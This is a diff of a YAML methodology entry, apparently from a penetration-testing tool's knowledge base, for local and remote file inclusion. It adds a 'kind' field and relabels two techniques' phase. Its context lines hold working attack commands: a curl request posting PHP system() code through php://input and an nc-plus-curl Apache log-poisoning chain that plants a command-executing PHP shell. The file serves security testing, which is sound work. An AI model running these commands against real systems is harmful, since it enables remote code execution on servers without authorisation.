@@ -1,5 +1,6 @@
 id: file-inclusion
 title: Local & Remote File Inclusion (LFI / RFI)
+kind: service
 category: web
 description: Methodology for LFI and RFI vulnerabilities. Covers Linux/Windows path traversal, PHP filter wrappers, php://input RCE, and log poisoning techniques.
 triggers:
@@ -47,7 +48,7 @@ techniques:
       - https://github.com/swisskyrepo/PayloadsAllTheThings
   - id: lfi-php-input
     title: PHP Input Wrapper RCE (php://input)
-    phase: exploitation
+    phase: foothold
     purpose: Execute arbitrary PHP code by posting code to the `php://input` stream if `allow_url_include = On`.
     commands:
       - cmd: curl -s -X POST --data "<?php system('id; whoami'); ?>" "{{TARGET_URL}}/index.php?page=php://input"
@@ -59,7 +60,7 @@ techniques:
       - https://github.com/swisskyrepo/PayloadsAllTheThings
   - id: lfi-apache-log-poison
     title: Apache Access Log Poisoning RCE
-    phase: exploitation
+    phase: foothold
     purpose: Inject PHP execution code into the Apache access log via User-Agent/URL request, then include `/var/log/apache2/access.log`.
     commands:
       - cmd: 'nc -nv {{TARGET}} {{PORT|80}} -c "GET <?php system(\$_GET[''c'']); ?> HTTP/1.1\r\nHost: {{TARGET}}\r\n\r\n" && curl -s "{{TARGET_URL}}/index.php?page=/var/log/apache2/access.log&c=id"'
